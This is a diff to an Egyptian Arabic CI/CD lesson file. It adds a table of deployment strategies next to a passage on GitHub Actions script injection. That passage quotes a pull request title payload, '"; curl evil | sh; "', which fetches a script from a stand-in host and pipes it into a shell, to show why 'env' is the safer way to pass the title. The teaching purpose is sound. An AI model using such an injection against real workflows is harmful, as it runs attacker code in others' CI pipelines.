@@ -242,6 +242,14 @@ lessons:
           TITLE: ${{ github.event.pull_request.title }}
         run: echo "PR: $TITLE"
     text: "الـ `${{ }}` بيتبدّل نصًا **قبل** ما الـ shell يشتغل. عنوان زي `\"; curl evil | sh; \"` هيبقى جزء من الـ script. مع `env` الـ shell بيستقبله كقيمة."
+  - type: table
+    title: طرق النشر
+    head: [الطريقة, الـ downtime, الرجوع, التمن]
+    rows:
+    - [Recreate, ثواني لدقايق, تشغيل النسخة القديمة, "الأبسط، ومناسبة لسيرفر واحد"]
+    - [Rolling, مفيش لو الـ readiness مظبوطة, تدريجي, "نسختين شغالين مع بعض، فالـ schema لازم تناسب الاتنين"]
+    - [Blue/green, مفيش, "فوري: تحويل الـ traffic", ضعف الموارد وقت النشر]
+    - [Canary, مفيش, سريع وبيأثر على نسبة صغيرة, "محتاج metrics تقدر تحكم بيها"]
   - type: callout
     tone: security
     title: تثبيت الـ actions
